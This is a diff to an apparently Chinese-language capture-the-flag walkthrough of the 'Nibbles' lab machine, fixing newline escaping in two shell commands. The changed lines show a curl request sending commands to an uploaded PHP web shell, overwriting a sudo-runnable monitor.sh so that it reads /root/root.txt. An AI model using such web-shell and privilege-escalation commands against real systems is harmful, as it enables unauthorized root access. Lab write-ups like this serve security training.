@@ -36,7 +36,7 @@ Release date: 2014-04-01
 
 ~~~bash
 $ TARGET_IP='<TARGET_IP>'
-$ printf '%s nibbles.trytopwn.test\\n' "$TARGET_IP" | sudo tee -a /etc/hosts
+$ printf '%s nibbles.trytopwn.test\n' "$TARGET_IP" | sudo tee -a /etc/hosts
 ~~~
 
 ## 2. 识别管理员账户并取得初始访问
@@ -138,7 +138,7 @@ $ curl --get --data-urlencode 'cmd=sudo -n -l' \
 
 ~~~bash
 $ curl --get --data-urlencode \
-  "cmd=printf '%s\\n' '#!/bin/sh' '/usr/bin/id > /tmp/nibbles-root-proof' '/bin/cat /root/root.txt > /tmp/nibbles-root-flag' '/bin/chmod 0644 /tmp/nibbles-root-flag' > /home/nibbler/personal/stuff/monitor.sh" \
+  "cmd=printf '%s\n' '#!/bin/sh' '/usr/bin/id > /tmp/nibbles-root-proof' '/bin/cat /root/root.txt > /tmp/nibbles-root-flag' '/bin/chmod 0644 /tmp/nibbles-root-flag' > /home/nibbler/personal/stuff/monitor.sh" \
   'http://<TARGET_IP>/nibbleblog/content/private/plugins/my_image/image.php'
 ~~~
 
